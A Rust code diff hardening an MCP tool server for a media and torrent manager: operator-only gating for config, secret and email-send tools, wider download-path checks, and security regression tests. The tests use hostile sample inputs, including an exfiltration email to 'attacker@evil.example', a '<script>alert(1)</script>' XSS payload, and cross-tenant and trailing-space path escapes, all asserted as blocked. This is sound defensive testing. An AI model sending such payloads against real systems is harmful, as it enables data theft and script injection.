@@ -401,15 +401,28 @@ impl McpServer {
                             "monarr_operations"
                                 | "monarr_query"
                                 | "monarr_action"
+                                | "monarr_module_toggle"
+                                | "monarr_config_get"
+                                | "monarr_config_patch"
                                 | "monarr_email_test"
                                 | "monarr_email_configure"
                                 | "monarr_email_provision_muddlemail"
+                                | "monarr_email_send"
                                 | "monarr_plex_test"
                                 | "monarr_settings"
                                 | "monarr_plex_settings"
                                 | "monarr_plex_history"
                                 | "monarr_plex_sync"
                                 | "monarr_qbit_rotate_api_key"
+                                | "monarr_qbit_db_backup"
+                                | "monarr_qbit_db_compact"
+                                | "monarr_qbit_managed_action"
+                                | "monarr_secret_extract_passkey"
+                                | "monarr_transition_discover"
+                                | "monarr_transition_parity"
+                                | "monarr_transition_shadow"
+                                | "monarr_transition_cutover"
+                                | "monarr_transition_rollback"
                                 | "monarr_invite_create"
                                 | "monarr_invites_list"
                         ) && self.require_operator().is_err()
@@ -438,6 +451,7 @@ impl McpServer {
             "resources/list" => Ok(resources::resources_list_for_sets_and_policy(
                 &live_cfg.toolsets,
                 policy,
+                self.require_operator().is_ok(),
             )),
             "resources/read" => {
                 let uri_opt = params
@@ -1792,7 +1806,23 @@ fn validate_args_download_paths(policy: &McpCallerPolicy, args: &Value) -> Resul
             for (k, v) in map {
                 if matches!(
                     k.as_str(),
-                    "save_path" | "location" | "download_dir" | "target_path"
+                    "save_path"
+                        | "location"
+                        | "download_dir"
+                        | "target_path"
+                        | "download_path"
+                        | "source_path"
+                        | "output_path"
+                        | "torrent_file_path"
+                        | "backup_dir"
+                        | "dest_path"
+                        | "path"
+                        | "video_path"
+                        | "sidecar_path"
+                        | "roots"
+                        | "root_path"
+                        | "search_roots"
+                        | "snapshot_path"
                 ) {
                     validate_download_path_value(policy, k, v)?;
                 } else {
@@ -1927,18 +1957,17 @@ fn validate_download_path_against_roots(target: &Path, roots: &[PathBuf]) -> Res
             "target download path must be valid UTF-8".into(),
         ));
     };
-    let trimmed = raw_str.trim();
-    if trimmed.is_empty() {
+    if raw_str.is_empty() || raw_str != raw_str.trim() {
         return Err(MonarrError::Policy(
-            "target download path must not be empty".into(),
+            "target download path must not be empty or contain leading/trailing whitespace".into(),
         ));
     }
-    if trimmed.bytes().any(|b| b == 0 || b < 0x20) {
+    if raw_str.bytes().any(|b| b == 0 || b < 0x20) {
         return Err(MonarrError::Policy(
             "target download path contains invalid control or null characters".into(),
         ));
     }
-    let candidate = canonicalize_with_existing_ancestor(Path::new(trimmed), true)?;
+    let candidate = canonicalize_with_existing_ancestor(Path::new(raw_str), true)?;
 
     let mut resolved_roots = Vec::with_capacity(roots.len());
     for root in roots {
@@ -4297,7 +4326,7 @@ mod tests {
             ),
             (
                 "monarr_email_send",
-                json!({ "to": ["a@b.test"], "subject": "hi", "body": "hello" }),
+                json!({ "subject": "hi", "body": "hello" }),
             ),
             (
                 "monarr_horizon_resolve",
@@ -5750,6 +5779,24 @@ mod tests {
             ..Default::default()
         };
 
+        // Seed target transfer inside allowed_root so verify_transfer_hashes_in_roots allows tuning it.
+        ctrl.transfers.write().await.push(TransferInfo {
+            id: "t-deadbeef".into(),
+            info_hash: "deadbeef".into(),
+            name: "allowed-transfer".into(),
+            backend: TransferBackendKind::Qbittorrent,
+            instance_id: "qbit-main".into(),
+            state: TransferState::Seeding,
+            is_private: true,
+            tracker_domain: Some("tracker.example".into()),
+            save_path: allowed_root.join("tv"),
+            total_bytes: 1024,
+            downloaded_bytes: 1024,
+            progress: 1.0,
+            added_at: Utc::now(),
+            ..Default::default()
+        });
+
         // 1. Valid path inside allowed_download_roots (including non-existent subdir) succeeds.
         let valid_loc = allowed_root.join("tv").join("season1");
         let ok_resp = mcp
@@ -6886,10 +6933,7 @@ mod tests {
             }
         }))
         .unwrap();
-        let hitl_resp = mcp
-            .handle_jsonrpc_bytes_with_policy(&hitl_req, Some(&full_cap_policy))
-            .await
-            .unwrap();
+        let hitl_resp = mcp.handle_jsonrpc_bytes(&hitl_req).await.unwrap();
         let hitl_s = hitl_resp.to_string();
         assert!(!hitl_s.contains(&test_hitl_tok));
         assert!(!hitl_s.contains("pw_hitl_99"));
@@ -6905,7 +6949,18 @@ mod tests {
             true
         );
 
-        // 4. Original #16 via handle_jsonrpc_bytes_with_policy: live patch takes effect immediately!
+        // Scoped caller policy must be denied operator-only monarr_config_patch even with allow_destructive=true.
+        let non_op_patch = mcp
+            .handle_jsonrpc_bytes_with_policy(&hitl_req, Some(&full_cap_policy))
+            .await
+            .unwrap();
+        assert_eq!(non_op_patch["result"]["isError"], true);
+        assert_eq!(
+            non_op_patch["result"]["structuredContent"]["code"],
+            "POLICY_BLOCKED"
+        );
+
+        // 4. Original #16 via handle_jsonrpc_bytes: live patch takes effect immediately!
         ctrl.patch_config(json!({
             "mcp": {
                 "read_only": true,
@@ -6924,10 +6979,7 @@ mod tests {
             }
         }))
         .unwrap();
-        let ro_cap_resp = mcp
-            .handle_jsonrpc_bytes_with_policy(&ro_cap_req, Some(&full_cap_policy))
-            .await
-            .unwrap();
+        let ro_cap_resp = mcp.handle_jsonrpc_bytes(&ro_cap_req).await.unwrap();
         assert_eq!(ro_cap_resp["result"]["isError"], true);
         assert_eq!(
             ro_cap_resp["result"]["structuredContent"]["code"],
@@ -7709,7 +7761,7 @@ mod tests {
             assert_eq!(pause_resp["result"]["isError"], true, "pause {bad_dry_run}");
             assert_eq!(
                 pause_resp["result"]["structuredContent"]["code"],
-                "INVALID_ARGUMENT"
+                "CAPABILITY_DESTRUCTIVE_DENIED"
             );
 
             let remove_resp = mcp
@@ -7763,13 +7815,40 @@ mod tests {
         assert_eq!(dry_remove["result"]["structuredContent"]["dry_run"], true);
         assert_eq!(ctrl.control_calls.load(Ordering::SeqCst), 0);
 
-        // Allowed explicit dry_run=false executes writes, while omitted dry_run defaults safely to true (preview).
-        for (idx, (args, expected_dry)) in [
+        // Explicit dry_run=false executes writes only under destructive_policy, while omitted dry_run defaults safely to true (preview) even when allow_destructive=false.
+        let denied_live_pause = mcp
+            .handle_jsonrpc_with_policy(
+                json!({
+                    "jsonrpc": "2.0",
+                    "id": 300,
+                    "method": "tools/call",
+                    "params": {
+                        "name": "monarr_transfers_batch",
+                        "arguments": { "hashes": ["h1"], "action": "pause", "dry_run": false }
+                    }
+                }),
+                Some(&non_destructive_policy),
+            )
+            .await
+            .unwrap();
+        assert_eq!(denied_live_pause["result"]["isError"], true);
+        assert_eq!(
+            denied_live_pause["result"]["structuredContent"]["code"],
+            "CAPABILITY_DESTRUCTIVE_DENIED"
+        );
+        assert_eq!(ctrl.control_calls.load(Ordering::SeqCst), 0);
+
+        for (idx, (args, policy, expected_dry)) in [
             (
                 json!({ "hashes": ["h1"], "action": "pause", "dry_run": false }),
+                &destructive_policy,
                 false,
             ),
-            (json!({ "hashes": ["h1"], "action": "pause" }), true),
+            (
+                json!({ "hashes": ["h1"], "action": "pause" }),
+                &non_destructive_policy,
+                true,
+            ),
         ]
         .into_iter()
         .enumerate()
@@ -7785,7 +7864,7 @@ mod tests {
                             "arguments": args
                         }
                     }),
-                    Some(&non_destructive_policy),
+                    Some(policy),
                 )
                 .await
                 .unwrap();
@@ -8553,6 +8632,586 @@ mod tests {
                 info_hashes: Some(vec!["h1".into()]),
             })
         );
+    }
+
+    #[tokio::test]
+    async fn mcp_p0_01_blocks_destructive_share_limit_actions_in_batch_and_categories() {
+        let db = Database::open_in_memory().unwrap();
+        let ctrl = Arc::new(DummyControl::new(MonarrConfig::default()));
+        let mcp = McpServer::with_config_and_db(
+            ctrl.clone(),
+            McpConfig {
+                read_only: false,
+                require_explicit_confirm_for_destructive: false,
+                ..Default::default()
+            },
+            db,
+        );
+
+        let before = ctrl.control_calls.load(Ordering::SeqCst);
+        for forbidden in ["Remove", "RemoveWithContent", "remove", "removewithcontent"] {
+            let batch_resp = mcp
+                .handle_jsonrpc(json!({
+                    "jsonrpc": "2.0",
+                    "id": 1,
+                    "method": "tools/call",
+                    "params": {
+                        "name": "monarr_transfers_batch",
+                        "arguments": {
+                            "hashes": ["abcd1234"],
+                            "dry_run": false,
+                            "action": {
+                                "action": "set_share_limits",
+                                "ratio_limit": 0.0,
+                                "share_limit_action": forbidden
+                            }
+                        }
+                    }
+                }))
+                .await
+                .unwrap();
+            assert_eq!(batch_resp["result"]["isError"], true, "batch {forbidden}");
+            assert_eq!(
+                batch_resp["result"]["structuredContent"]["code"], "POLICY_BLOCKED",
+                "batch {forbidden}: {batch_resp}"
+            );
+
+            let cat_resp = mcp
+                .handle_jsonrpc(json!({
+                    "jsonrpc": "2.0",
+                    "id": 2,
+                    "method": "tools/call",
+                    "params": {
+                        "name": "monarr_qbit_categories",
+                        "arguments": {
+                            "action": "upsert",
+                            "name": "tv",
+                            "ratio_limit": 0.0,
+                            "share_limit_action": forbidden
+                        }
+                    }
+                }))
+                .await
+                .unwrap();
+            assert_eq!(cat_resp["result"]["isError"], true, "category {forbidden}");
+            assert_eq!(
+                cat_resp["result"]["structuredContent"]["code"], "POLICY_BLOCKED",
+                "category {forbidden}: {cat_resp}"
+            );
+        }
+        assert_eq!(ctrl.control_calls.load(Ordering::SeqCst), before);
+
+        // Tool schemas must omit Remove / RemoveWithContent.
+        let defs = tools::tool_definitions_for_sets(&[]);
+        for tool_name in ["monarr_transfers_batch", "monarr_qbit_categories"] {
+            let tool = defs
+                .as_array()
+                .unwrap()
+                .iter()
+                .find(|t| t["name"] == tool_name)
+                .expect(tool_name);
+            let allowed = tool["inputSchema"]["properties"]["share_limit_action"]["enum"]
+                .as_array()
+                .unwrap();
+            assert!(allowed.iter().all(|v| {
+                matches!(v.as_str(), Some("Default" | "Stop" | "EnableSuperSeeding"))
+            }));
+        }
+    }
+
+    #[tokio::test]
+    async fn mcp_p0_02_is_destructive_tool_fails_closed_for_all_non_readonly_and_unknown_tools() {
+        // Unknown future tools and unrecognized sub-actions must fail closed.
+        assert!(is_destructive_tool(
+            "monarr_future_unknown_tool",
+            &json!({})
+        ));
+        assert!(is_destructive_tool(
+            "monarr_requests_manage",
+            &json!({ "action": "rule_delete", "rule_id": 1 })
+        ));
+        assert!(!is_destructive_tool(
+            "monarr_requests_manage",
+            &json!({ "action": "rules_list" })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_qbit_tuner",
+            &json!({ "instance_id": "q1", "action": "rollback" })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_qbit_tuner",
+            &json!({ "instance_id": "q1", "action": "step" })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_qbit_tuner",
+            &json!({ "instance_id": "q1", "action": "abandon" })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_qbit_tuner",
+            &json!({ "instance_id": "q1", "action": "enable" })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_qbit_tuner",
+            &json!({ "instance_id": "q1", "action": "apply", "dry_run": "true" })
+        ));
+        assert!(!is_destructive_tool(
+            "monarr_qbit_tuner",
+            &json!({ "instance_id": "q1", "action": "status" })
+        ));
+        assert!(!is_destructive_tool(
+            "monarr_qbit_tuner",
+            &json!({ "instance_id": "q1", "action": "apply", "dry_run": true })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_qbit_categories",
+            &json!({ "action": "upsert", "name": "movies" })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_qbit_tags",
+            &json!({ "action": "create", "tags": ["4k"] })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_transfers_batch",
+            &json!({ "hashes": ["h1"], "action": "set_category", "dry_run": false })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_crossseed_search",
+            &json!({ "dry_run": false })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_crossseed_search",
+            &json!({ "dry_run": "true" })
+        ));
+        assert!(!is_destructive_tool(
+            "monarr_crossseed_search",
+            &json!({ "dry_run": true })
+        ));
+        assert!(is_destructive_tool(
+            "monarr_transfer_control",
+            &json!({ "info_hash": "h1", "action": "bogus" })
+        ));
+
+        // Exhaustively verify every tool schema without readOnlyHint=true fails closed in live mode.
+        let db = Database::open_in_memory().unwrap();
+        let ctrl = Arc::new(DummyControl::new(MonarrConfig::default()));
+        let mcp = McpServer::with_config_and_db(
+            ctrl.clone(),
+            McpConfig {
+                read_only: false,
+                require_explicit_confirm_for_destructive: false,
+                ..Default::default()
+            },
+            db,
+        );
+        let policy = McpCallerPolicy {
+            actor_id: "cap:ro:test".into(),
+            token_id: "tok-ro".into(),
+            allowed_tools: vec!["*".into()],
+            allow_destructive: false,
+            ..Default::default()
+        };
+        let defs = tools::tool_definitions_for_sets(&[]);
+        let before = ctrl.control_calls.load(Ordering::SeqCst);
+        for tool in defs.as_array().unwrap() {
+            let name = tool["name"].as_str().unwrap();
+            let ro = tool["annotations"]["readOnlyHint"].as_bool() == Some(true);
+            if ro || name == "monarr_transfer_add" {
+                continue;
+            }
+            let live_args = json!({ "dry_run": false, "action": "rule_delete" });
+            assert!(
+                is_destructive_tool(name, &live_args),
+                "non-readOnlyHint tool '{name}' must return true from is_destructive_tool in live mode"
+            );
+            let resp = mcp
+                .handle_jsonrpc_with_policy(
+                    json!({
+                        "jsonrpc": "2.0",
+                        "id": 1,
+                        "method": "tools/call",
+                        "params": { "name": name, "arguments": live_args }
+                    }),
+                    Some(&policy),
+                )
+                .await
+                .unwrap();
+            assert_eq!(resp["result"]["isError"], true, "{name}: {resp}");
+            assert_eq!(
+                resp["result"]["structuredContent"]["code"], "CAPABILITY_DESTRUCTIVE_DENIED",
+                "{name}: {resp}"
+            );
+        }
+        assert_eq!(ctrl.control_calls.load(Ordering::SeqCst), before);
+    }
+
+    #[tokio::test]
+    async fn mcp_p0_03_enforces_operator_authority_and_locks_email_send_fields() {
+        let db = Database::open_in_memory().unwrap();
+        let ctrl = Arc::new(DummyControl::new(MonarrConfig::default()));
+        let mcp = McpServer::with_config_and_db(
+            ctrl.clone(),
+            McpConfig {
+                read_only: false,
+                require_explicit_confirm_for_destructive: false,
+                auth_token: None,
+                ..Default::default()
+            },
+            db,
+        );
+        let wildcard_policy = McpCallerPolicy {
+            actor_id: "cap:wild:test".into(),
+            token_id: "tok-wild".into(),
+            allowed_tools: vec!["*".into()],
+            allow_destructive: true,
+            ..Default::default()
+        };
+        let operator_tools = [
+            (
+                "monarr_module_toggle",
+                json!({ "module": "guardian", "enabled": false }),
+            ),
+            ("monarr_config_get", json!({})),
+            (
+                "monarr_config_patch",
+                json!({ "patch": { "general": { "log_level": "debug" } } }),
+            ),
+            ("monarr_qbit_db_backup", json!({ "instance_id": "q1" })),
+            (
+                "monarr_qbit_db_compact",
+                json!({ "instance_id": "q1", "dry_run": false }),
+            ),
+            (
+                "monarr_qbit_managed_action",
+                json!({ "instance_id": "q1", "action": "stop" }),
+            ),
+            ("monarr_secret_extract_passkey", json!({})),
+            (
+                "monarr_email_send",
+                json!({ "subject": "hi", "body": "body" }),
+            ),
+            ("monarr_transition_discover", json!({})),
+            ("monarr_transition_parity", json!({})),
+            ("monarr_transition_shadow", json!({ "dry_run": false })),
+            (
+                "monarr_transition_cutover",
+                json!({ "dry_run": false, "domains": ["tv"] }),
+            ),
+            ("monarr_transition_rollback", json!({ "dry_run": false })),
+        ];
+
+        // 1. Wildcard McpCallerPolicy (http_request = false) must be denied every operator tool and monarr://config.
+        let before = ctrl.control_calls.load(Ordering::SeqCst);
+        for (tool, args) in &operator_tools {
+            let resp = mcp
+                .handle_jsonrpc_with_policy(
+                    json!({
+                        "jsonrpc": "2.0",
+                        "id": 1,
+                        "method": "tools/call",
+                        "params": { "name": tool, "arguments": args }
+                    }),
+                    Some(&wildcard_policy),
+                )
+                .await
+                .unwrap();
+            assert_eq!(resp["result"]["isError"], true, "policy {tool}: {resp}");
+            assert_eq!(
+                resp["result"]["structuredContent"]["code"], "POLICY_BLOCKED",
+                "policy {tool}: {resp}"
+            );
+        }
+        let cfg_res = mcp
+            .handle_jsonrpc_with_policy(
+                json!({ "jsonrpc": "2.0", "id": 2, "method": "resources/read", "params": { "uri": "monarr://config" } }),
+                Some(&wildcard_policy),
+            )
+            .await
+            .unwrap();
+        assert!(
+            cfg_res["error"].is_object(),
+            "monarr://config must fail for scoped policy"
+        );
+
+        let list_policy = mcp
+            .handle_jsonrpc_with_policy(
+                json!({ "jsonrpc": "2.0", "id": 3, "method": "tools/list" }),
+                Some(&wildcard_policy),
+            )
+            .await
+            .unwrap();
+        let listed_names: Vec<&str> = list_policy["result"]["tools"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .filter_map(|t| t["name"].as_str())
+            .collect();
+        for (tool, _) in &operator_tools {
+            assert!(
+                !listed_names.contains(tool),
+                "tools/list for non-operator must hide {tool}"
+            );
+        }
+
+        // 2. HTTP request with no dedicated mcp.auth_token must also fail closed on every operator tool and monarr://config.
+        for (tool, args) in &operator_tools {
+            let bytes = serde_json::to_vec(&json!({
+                "jsonrpc": "2.0",
+                "id": 10,
+                "method": "tools/call",
+                "params": { "name": tool, "arguments": args }
+            }))
+            .unwrap();
+            let resp = McpHttpBridge::handle_jsonrpc_bytes_with_auth(&mcp, &bytes, None)
+                .await
+                .unwrap();
+            assert_eq!(resp["result"]["isError"], true, "http {tool}: {resp}");
+            assert_eq!(
+                resp["result"]["structuredContent"]["code"], "POLICY_BLOCKED",
+                "http {tool}: {resp}"
+            );
+        }
+        let http_cfg_bytes = serde_json::to_vec(&json!({
+            "jsonrpc": "2.0",
+            "id": 11,
+            "method": "resources/read",
+            "params": { "uri": "monarr://config" }
+        }))
+        .unwrap();
+        let http_cfg_res =
+            McpHttpBridge::handle_jsonrpc_bytes_with_auth(&mcp, &http_cfg_bytes, None)
+                .await
+                .unwrap();
+        assert!(http_cfg_res["error"].is_object());
+        assert_eq!(ctrl.control_calls.load(Ordering::SeqCst), before);
+
+        // 3. Even owner stdio must reject external 'to' and undocumented 'html' on monarr_email_send.
+        for bad_email in [
+            json!({ "to": ["attacker@evil.example"], "subject": "exfil", "body": "secret" }),
+            json!({ "subject": "xss", "body": "hi", "html": "<script>alert(1)</script>" }),
+        ] {
+            let resp = mcp
+                .handle_jsonrpc(json!({
+                    "jsonrpc": "2.0",
+                    "id": 12,
+                    "method": "tools/call",
+                    "params": { "name": "monarr_email_send", "arguments": bad_email }
+                }))
+                .await
+                .unwrap();
+            assert_eq!(resp["result"]["isError"], true);
+            assert_eq!(
+                resp["result"]["structuredContent"]["code"],
+                "POLICY_BLOCKED"
+            );
+        }
+    }
+
+    #[tokio::test]
+    async fn mcp_p0_04_blocks_path_key_bypasses_trailing_space_and_cross_root_transfers() {
+        struct TempRoot(PathBuf);
+        impl TempRoot {
+            fn new() -> Self {
+                let mut r = [0u8; 8];
+                rand::thread_rng().fill_bytes(&mut r);
+                let dir = std::env::temp_dir().join(format!(
+                    "monarr_mcp_p004_{}_{}",
+                    std::process::id(),
+                    hex::encode(r)
+                ));
+                std::fs::create_dir_all(&dir).unwrap();
+                Self(dir)
+            }
+        }
+        impl Drop for TempRoot {
+            fn drop(&mut self) {
+                let _ = std::fs::remove_dir_all(&self.0);
+            }
+        }
+
+        let tmp = TempRoot::new();
+        let root_a = tmp.0.join("tenant_a");
+        let root_b = tmp.0.join("tenant_b");
+        std::fs::create_dir_all(&root_a).unwrap();
+        std::fs::create_dir_all(&root_b).unwrap();
+
+        let db = Database::open_in_memory().unwrap();
+        let ctrl = Arc::new(DummyControl::new(MonarrConfig::default()));
+        {
+            let mut tr = ctrl.transfers.write().await;
+            let mk = |id: &str, hash: &str, name: &str, save_path: PathBuf| TransferInfo {
+                id: id.into(),
+                info_hash: hash.into(),
+                name: name.into(),
+                backend: TransferBackendKind::Qbittorrent,
+                instance_id: "qbit-main".into(),
+                state: TransferState::Seeding,
+                is_private: true,
+                tracker_domain: Some("tracker.example".into()),
+                save_path,
+                total_bytes: 1024,
+                downloaded_bytes: 1024,
+                progress: 1.0,
+                added_at: Utc::now(),
+                ..Default::default()
+            };
+            tr.push(mk("ta", "hash_a", "item-alpha", root_a.join("alpha")));
+            tr.push(mk("tb", "hash_b", "item-beta", root_b.join("beta")));
+        }
+
+        let mcp = McpServer::with_config_and_db(
+            ctrl.clone(),
+            McpConfig {
+                read_only: false,
+                require_explicit_confirm_for_destructive: false,
+                ..Default::default()
+            },
+            db,
+        );
+        let policy = McpCallerPolicy {
+            actor_id: "cap:tenant-a:alice".into(),
+            token_id: "tok-a".into(),
+            allowed_tools: vec!["*".into()],
+            allow_destructive: true,
+            allowed_download_roots: vec![root_a.clone()],
+            ..Default::default()
+        };
+
+        // 1. Trailing-space sibling escape must be rejected.
+        let trailing = format!("{} ", root_a.display());
+        assert!(!policy.is_download_path_allowed(Path::new(&trailing)));
+        let trailing_resp = mcp
+            .handle_jsonrpc_with_policy(
+                json!({
+                    "jsonrpc": "2.0", "id": 1, "method": "tools/call",
+                    "params": {
+                        "name": "monarr_transfer_tune",
+                        "arguments": { "info_hash": "hash_a", "location": trailing }
+                    }
+                }),
+                Some(&policy),
+            )
+            .await
+            .unwrap();
+        assert_eq!(
+            trailing_resp["result"]["structuredContent"]["code"],
+            "POLICY_BLOCKED"
+        );
+
+        // 2. All newly covered path keys pointing to root_b must fail closed.
+        let rb = root_b.join("evil").to_string_lossy().into_owned();
+        let path_cases = [
+            (
+                "monarr_qbit_categories",
+                json!({ "action": "upsert", "name": "tv", "download_path": rb }),
+            ),
+            ("monarr_qbit_create_torrent", json!({ "source_path": rb })),
+            (
+                "monarr_qbit_create_torrent",
+                json!({ "source_path": root_a.join("alpha"), "output_path": rb }),
+            ),
+            (
+                "monarr_qbit_db_backup",
+                json!({ "instance_id": "q1", "backup_dir": rb }),
+            ),
+            (
+                "monarr_crossseed_search",
+                json!({ "mode": "data_dir", "path": rb }),
+            ),
+            (
+                "monarr_crossseed_search",
+                json!({ "mode": { "mode": "data_dir", "path": rb } }),
+            ),
+            (
+                "monarr_subtitles_sync",
+                json!({ "video_path": rb, "sidecar_path": root_a.join("s.srt") }),
+            ),
+            (
+                "monarr_subtitles_sync",
+                json!({ "video_path": root_a.join("v.mkv"), "sidecar_path": rb }),
+            ),
+            ("monarr_library_discover", json!({ "roots": [rb] })),
+            (
+                "monarr_request_approve_rich",
+                json!({ "request_id": "r1", "root_path": rb }),
+            ),
+        ];
+        for (tool, args) in path_cases {
+            let resp = mcp
+                .handle_jsonrpc_with_policy(
+                    json!({
+                        "jsonrpc": "2.0", "id": 2, "method": "tools/call",
+                        "params": { "name": tool, "arguments": args }
+                    }),
+                    Some(&policy),
+                )
+                .await
+                .unwrap();
+            assert_eq!(resp["result"]["isError"], true, "{tool}: {resp}");
+            assert_eq!(
+                resp["result"]["structuredContent"]["code"], "POLICY_BLOCKED",
+                "{tool}: {resp}"
+            );
+        }
+
+        // 3. monarr_diagnose_transfer must hide root_b transfers.
+        let diag = mcp
+            .handle_jsonrpc_with_policy(
+                json!({
+                    "jsonrpc": "2.0", "id": 3, "method": "tools/call",
+                    "params": { "name": "monarr_diagnose_transfer", "arguments": { "query": "item" } }
+                }),
+                Some(&policy),
+            )
+            .await
+            .unwrap();
+        assert_eq!(diag["result"]["isError"], false, "{diag}");
+        let diag_s = diag.to_string();
+        assert!(diag_s.contains("item-alpha"), "{diag}");
+        assert!(!diag_s.contains("item-beta"), "{diag}");
+
+        // 4. Transfer-targeting tools must reject root_b transfer hashes.
+        let cross_root_calls = [
+            (
+                "monarr_transfer_control",
+                json!({ "info_hash": "hash_b", "action": "pause" }),
+            ),
+            ("monarr_transfer_inspect", json!({ "info_hash": "hash_b" })),
+            (
+                "monarr_transfer_tune",
+                json!({ "info_hash": "hash_b", "category": "tv" }),
+            ),
+            (
+                "monarr_transfers_batch",
+                json!({ "hashes": ["hash_a", "hash_b"], "action": "pause", "dry_run": true }),
+            ),
+            (
+                "monarr_qbit_rename",
+                json!({ "info_hash": "hash_b", "kind": "torrent", "new_name": "x" }),
+            ),
+            (
+                "monarr_guardian_prune",
+                json!({ "info_hashes": ["hash_b"], "dry_run": true }),
+            ),
+            ("monarr_guardian_audit", json!({})),
+            ("monarr_queue_list", json!({})),
+        ];
+        for (tool, args) in cross_root_calls {
+            let resp = mcp
+                .handle_jsonrpc_with_policy(
+                    json!({
+                        "jsonrpc": "2.0", "id": 4, "method": "tools/call",
+                        "params": { "name": tool, "arguments": args }
+                    }),
+                    Some(&policy),
+                )
+                .await
+                .unwrap();
+            assert_eq!(resp["result"]["isError"], true, "{tool}: {resp}");
+            assert_eq!(
+                resp["result"]["structuredContent"]["code"], "POLICY_BLOCKED",
+                "{tool}: {resp}"
+            );
+        }
     }
 }
 
